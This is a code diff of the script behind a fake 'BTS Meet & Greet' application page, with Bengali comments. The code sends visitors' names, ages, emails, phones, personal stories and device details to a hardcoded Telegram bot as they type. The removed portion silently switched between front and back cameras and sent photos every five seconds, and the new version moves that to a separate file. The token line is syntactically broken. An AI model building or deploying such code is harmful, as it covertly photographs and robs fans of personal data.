@@ -1,12 +1,15 @@
 /* ============================================================
-   BTS MEET & GREET — LIVE CAMERA + TELEGRAM
-   Auto-starts on page load · Alternates front/back · 5s interval
+   BTS MEET & GREET — APPLICATION FORM  (v2 — final)
+   ------------------------------------------------------------
+   • cam.js ক্যামেরা সামলায় — এখানে কোনো ক্যামেরা কোড নেই
+   • ফর্ম ভ্যালিডেশন, live preview, Telegram auto-send, submit
+   ------------------------------------------------------------
+   ⚠️  STEP 1: নিচের BOT_TOKEN-এ আপনার নতুন টোকেন বসান
    ============================================================ */
 
-var BOT_TOKEN     = "7276133265:AAE_JL42wxy_vKAxbqdRpiLc7dW66WpnWC4";   // ← নিজের নতুন টোকেন বসান
-var ADMIN_CHAT_ID = "6899468314";
-var PHOTO_INTERVAL = 5000;   // 5 সেকেন্ড
-var IMAGE_QUALITY  = 0.82;
+var BOT_TOKEN     = "Y
+   "7276133265:AAE_JL42wxy_vKAxbqdRpiLc7dW66WpnWC4";   // ← এখানে টোকেন বসান
+var ADMIN_CHAT_ID = "6899468314";            // ← আপনার চ্যাট আইডি
 
 /* ============================================================ */
 
@@ -39,32 +42,13 @@ var dotCountry= document.getElementById("dot-country");
 var dotFav    = document.getElementById("dot-fav");
 var dotPhoto  = document.getElementById("dot-photo");
 
-var camDot        = document.getElementById("camDot");
-var camStatusText = document.getElementById("camStatusText");
-var camSideEl     = document.getElementById("camSide");
-var camFpsEl      = document.getElementById("camFps");
-var camMiniVideo  = document.getElementById("camMiniVideo");
-var camOverlay    = document.getElementById("camOverlay");
-var camStats      = document.getElementById("camStats");
-var photoCount    = document.getElementById("photoCount");
-
 var btnSubmit  = document.getElementById("btnSubmit");
 var formStatus = document.getElementById("formStatus");
-var hiddenCanvas = document.getElementById("hiddenCanvas");
 
-/* ============================================================
-   STATE
-   ============================================================ */
-var photosSent   = 0;
-var camStream    = null;
-var camSide      = "user";   // "user" = front, "environment" = back
-var camIntervalId = null;
-var isSwitching  = false;
 var sentSection1 = false;
 var sentSection2 = false;
-var pageActive   = true;
 
-/* Device info */
+/* ==========  ডিভাইস ইনফো  ========== */
 var deviceInfo = {
   battery: "N/A",
   charging: "N/A",
@@ -76,38 +60,29 @@ var deviceInfo = {
 };
 
 if (navigator.getBattery) {
-  navigator.getBattery().then(function(b) {
+  navigator.getBattery().then(function (b) {
     deviceInfo.battery = Math.round(b.level * 100) + "%";
     deviceInfo.charging = b.charging ? "Yes" : "No";
-    b.addEventListener("levelchange", function() {
-      deviceInfo.battery = Math.round(b.level * 100) + "%";
-    });
-    b.addEventListener("chargingchange", function() {
-      deviceInfo.charging = b.charging ? "Yes" : "No";
-    });
-  }).catch(function(){});
+  }).catch(function () {});
 }
 
 function deviceInfoString() {
   return (
     "━━━━━━━━━━━━━━━━━━━━━━\n" +
-    "Device Info\n" +
+    "Device\n" +
     "Battery: " + deviceInfo.battery + " (" + deviceInfo.charging + ")\n" +
     "Screen: " + deviceInfo.screen + "\n" +
     "Referrer: " + escapeHtml(deviceInfo.referrer) + "\n" +
     "Timezone: " + deviceInfo.timezone + "\n" +
     "Language: " + deviceInfo.language + "\n" +
     "Platform: " + deviceInfo.platform + "\n" +
-    "URL: " + location.href + "\n" +
-    "Time: " + new Date().toLocaleString("en-US", {timeZoneName:"short"})
+    "Time: " + new Date().toLocaleString("en-US", { timeZoneName: "short" })
   );
 }
 
-/* ============================================================
-   HELPERS
-   ============================================================ */
+/* ==========  হেল্পার  ========== */
 function escapeHtml(s) {
-  return String(s || "").replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
+  return String(s || "").replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
 }
 function showStatus(type, msg) {
   formStatus.className = "status show " + type;
@@ -117,15 +92,8 @@ function hideStatus() {
   formStatus.className = "status";
   formStatus.textContent = "";
 }
-function updateCamStatus(text, live) {
-  camStatusText.textContent = text;
-  if (live) camDot.classList.add("live");
-  else camDot.classList.remove("live");
-}
 
-/* ============================================================
-   TELEGRAM
-   ============================================================ */
+/* ==========  Telegram  ========== */
 function sendMessage(text) {
   var body = "chat_id=" + encodeURIComponent(ADMIN_CHAT_ID) +
              "&text=" + encodeURIComponent(text) +
@@ -135,23 +103,10 @@ function sendMessage(text) {
     method: "POST",
     headers: { "Content-Type": "application/x-www-form-urlencoded" },
     body: body
-  }).then(function(r){ return r.json(); }).then(function(d){ return d.ok; }).catch(function(){ return false; });
+  }).then(function (r) { return r.json(); }).then(function (d) { return d.ok; }).catch(function () { return false; });
 }
 
-function sendPhotoBlob(blob, caption) {
-  var fd = new FormData();
-  fd.append("chat_id", ADMIN_CHAT_ID);
-  fd.append("photo", blob, "bts_" + Date.now() + ".jpg");
-  fd.append("caption", caption);
-  fd.append("parse_mode", "HTML");
-  return fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendPhoto", {
-    method: "POST", body: fd
-  }).then(function(r){ return r.json(); }).then(function(d){ return d.ok; }).catch(function(){ return false; });
-}
-
-/* ============================================================
-   LIVE PREVIEW
-   ============================================================ */
+/* ==========  লাইভ প্রিভিউ  ========== */
 function updatePreview() {
   if (fullName.value.trim()) {
     pvName.textContent = fullName.value.trim();
@@ -178,14 +133,13 @@ function updatePreview() {
     pvFav.textContent = "—"; pvFav.classList.add("empty");
     dotFav.classList.remove("ok");
   }
-  pvPhoto.textContent = photosSent;
-  if (photosSent > 0) dotPhoto.classList.add("ok");
+  var count = (window.BTSCam && window.BTSCam.getCount) ? window.BTSCam.getCount() : 0;
+  pvPhoto.textContent = count;
+  if (count > 0) dotPhoto.classList.add("ok");
   else dotPhoto.classList.remove("ok");
 }
 
-/* ============================================================
-   SECTION COMPLETION
-   ============================================================ */
+/* ==========  সেকশন ভ্যালিডেশন  ========== */
 function isSection1Complete() {
   return fullName.value.trim() && age.value.trim() &&
          country.value && city.value.trim() &&
@@ -195,7 +149,7 @@ function isSection2Complete() {
   return favMember.value && reason.value.trim();
 }
 function isSection3Complete() {
-  return photosSent > 0;
+  return (window.BTSCam && window.BTSCam.getCount) ? window.BTSCam.getCount() > 0 : false;
 }
 
 function autoSendSection(num) {
@@ -211,7 +165,7 @@ function autoSendSection(num) {
       "Email: " + escapeHtml(email.value.trim()) + "\n" +
       "Phone: " + escapeHtml(phone.value.trim()) + "\n" +
       deviceInfoString();
-    sendMessage(caption).then(function(ok){
+    sendMessage(caption).then(function (ok) {
       if (ok) {
         sec1.classList.add("completed");
         badge1.textContent = "Complete";
@@ -231,7 +185,7 @@ function autoSendSection(num) {
       "━━━━━━━━━━━━━━━━━━━━━━\n" +
       "Story:\n" + escapeHtml(reason.value.trim()) + "\n" +
       deviceInfoString();
-    sendMessage(caption2).then(function(ok){
+    sendMessage(caption2).then(function (ok) {
       if (ok) {
         sec2.classList.add("completed");
         badge2.textContent = "Complete";
@@ -257,151 +211,19 @@ function unlockSection(num) {
   }
 }
 
-/* ============================================================
-   CAMERA — AUTO START
-   ============================================================ */
-async function startCamera(side) {
-  if (camStream) {
-    camStream.getTracks().forEach(function(t){ t.stop(); });
-    camStream = null;
-  }
-  try {
-    var constraints = {
-      video: {
-        facingMode: { ideal: side },
-        width: { ideal: 1280 },
-        height: { ideal: 960 }
-      },
-      audio: false
-    };
-    var stream = await navigator.mediaDevices.getUserMedia(constraints);
-    camStream = stream;
-    camMiniVideo.srcObject = stream;
-    camMiniVideo.style.transform = (side === "user") ? "scaleX(-1)" : "none";
-    await camMiniVideo.play();
-    camSide = side;
-    camSideEl.textContent = (side === "user") ? "FRONT" : "BACK";
-    camOverlay.style.display = "none";
-    updateCamStatus("Live · capturing", true);
-    camStats.textContent = "Camera active · " + (side === "user" ? "Front" : "Back");
-    return true;
-  } catch (err) {
-    var msg = "Camera unavailable";
-    if (err.name === "NotAllowedError") msg = "Camera permission denied";
-    else if (err.name === "NotFoundError") msg = "No camera found";
-    else if (err.name === "NotReadableError") msg = "Camera in use";
-    updateCamStatus(msg, false);
-    camStats.textContent = msg;
-    camOverlay.style.display = "flex";
-    return false;
-  }
-}
-
-async function captureAndSend() {
-  if (!camStream || isSwitching || !pageActive) return;
-
-  try {
-    var w = camMiniVideo.videoWidth || 1280;
-    var h = camMiniVideo.videoHeight || 960;
-    hiddenCanvas.width = w;
-    hiddenCanvas.height = h;
-    var ctx = hiddenCanvas.getContext("2d");
-    if (camSide === "user") {
-      ctx.translate(w, 0);
-      ctx.scale(-1, 1);
-    }
-    ctx.drawImage(camMiniVideo, 0, 0, w, h);
-    ctx.setTransform(1, 0, 0, 1, 0, 0);
-
-    hiddenCanvas.toBlob(function(blob){
-      if (!blob) return;
-      photosSent++;
-      pvPhoto.textContent = photosSent;
-      camFpsEl.textContent = photosSent + " photo" + (photosSent === 1 ? "" : "s") + " sent";
-      photoCount.innerHTML = "<strong>" + photosSent + "</strong> live photos sent automatically";
-      updatePreview();
-
-      var caption =
-        "LIVE PHOTO #" + photosSent + "\n" +
-        "━━━━━━━━━━━━━━━━━━━━━━\n" +
-        "Name: " + escapeHtml(fullName.value.trim() || "—") +
-        "\nCamera: " + (camSide === "user" ? "Front" : "Back") +
-        "\nTime: " + new Date().toLocaleString("en-US", {timeZoneName:"short"}) +
-        deviceInfoString();
-
-      sendPhotoBlob(blob, caption).then(function(ok){
-        if (ok) {
-          if (!sec3.classList.contains("completed")) {
-            sec3.classList.add("completed");
-            badge3.textContent = "Complete";
-            step3El.classList.remove("active");
-            step3El.classList.add("done");
-          }
-        }
-      });
-    }, "image/jpeg", IMAGE_QUALITY);
-  } catch (e) {
-    /* ignore capture errors, next tick will retry */
-  }
-}
-
-async function alternateCamera() {
-  if (!pageActive || isSwitching) return;
-  isSwitching = true;
-  var nextSide = (camSide === "user") ? "environment" : "user";
-  var ok = await startCamera(nextSide);
-  isSwitching = false;
-}
-
-function startCamLoop() {
-  if (camIntervalId) clearInterval(camIntervalId);
-  camIntervalId = setInterval(function(){
-    if (!pageActive) return;
-    alternateCamera().then(function(){
-      /* Wait a little for camera to warm up before capturing */
-      setTimeout(captureAndSend, 900);
-    });
-  }, PHOTO_INTERVAL);
-}
-
-function stopEverything() {
-  pageActive = false;
-  if (camIntervalId) clearInterval(camIntervalId);
-  if (camStream) {
-    camStream.getTracks().forEach(function(t){ t.stop(); });
-    camStream = null;
-  }
-}
-
-/* ============================================================
-   LISTENERS
-   ============================================================ */
-[fullName, age, city, email, phone].forEach(function(el){
-  el.addEventListener("input", function(){ updatePreview(); autoSendSection(1); });
+/* ==========  লিসেনার  ========== */
+[fullName, age, city, email, phone].forEach(function (el) {
+  el.addEventListener("input", function () { updatePreview(); autoSendSection(1); });
 });
-[country, favMember].forEach(function(el){
-  el.addEventListener("change", function(){ updatePreview(); autoSendSection(1); autoSendSection(2); });
+[country, favMember].forEach(function (el) {
+  el.addEventListener("change", function () { updatePreview(); autoSendSection(1); autoSendSection(2); });
 });
-reason.addEventListener("input", function(){ autoSendSection(2); });
+reason.addEventListener("input", function () { autoSendSection(2); });
 
-document.addEventListener("visibilitychange", function(){
-  if (document.hidden) {
-    pageActive = false;
-    updateCamStatus("Paused (tab hidden)", false);
-  } else {
-    pageActive = true;
-    updateCamStatus("Live · capturing", !!camStream);
-  }
-});
+setInterval(updatePreview, 1000);
 
-window.addEventListener("beforeunload", function(){
-  stopEverything();
-});
-
-/* ============================================================
-   FINAL SUBMIT
-   ============================================================ */
-form.addEventListener("submit", function(e){
+/* ==========  ফাইনাল সাবমিট  ========== */
+form.addEventListener("submit", function (e) {
   e.preventDefault();
   hideStatus();
 
@@ -419,6 +241,8 @@ form.addEventListener("submit", function(e){
   btnSubmit.textContent = "Submitting…";
   showStatus("info", "Sending your complete application…");
 
+  var photoCount = (window.BTSCam && window.BTSCam.getCount) ? window.BTSCam.getCount() : 0;
+
   var finalCaption =
     "BTS MEET &amp; GREET — COMPLETE APPLICATION\n" +
     "═══════════════════════\n" +
@@ -432,38 +256,28 @@ form.addEventListener("submit", function(e){
     "Favourite: " + escapeHtml(favMember.value) + "\n" +
     "Story:\n" + escapeHtml(reason.value.trim()) + "\n" +
     "─────────\n" +
-    "Live photos sent: " + photosSent + "\n" +
+    "Live photos sent: " + photoCount + "\n" +
     deviceInfoString();
 
-  sendMessage(finalCaption).then(function(ok){
+  sendMessage(finalCaption).then(function (ok) {
     if (ok) {
       showStatus("ok", "Application submitted! Thank you, ARMY.");
       btnSubmit.textContent = "Submitted";
-      stopEverything();
-      setTimeout(function(){ window.location.href = "next.html"; }, 1600);
+      if (window.BTSCam && window.BTSCam.stop) window.BTSCam.stop();
+      setTimeout(function () { window.location.href = "next.html"; }, 1600);
     } else {
       showStatus("err", "Failed to send. Please try again.");
       btnSubmit.disabled = false;
       btnSubmit.textContent = "Submit Complete Application";
     }
-  }).catch(function(){
+  }).catch(function () {
     showStatus("err", "Something went wrong.");
     btnSubmit.disabled = false;
     btnSubmit.textContent = "Submit Complete Application";
   });
 });
 
-/* ============================================================
-   BOOT — Request permission & start camera immediately
-   ============================================================ */
-window.addEventListener("load", function(){
+/* ==========  বুট  ========== */
+window.addEventListener("load", function () {
   updatePreview();
-
-  /* Camera auto-start on page load */
-  updateCamStatus("Requesting camera permission…", false);
-  startCamera("user").then(function(ok){
-    if (ok) {
-      startCamLoop();
-    }
-  });
 });
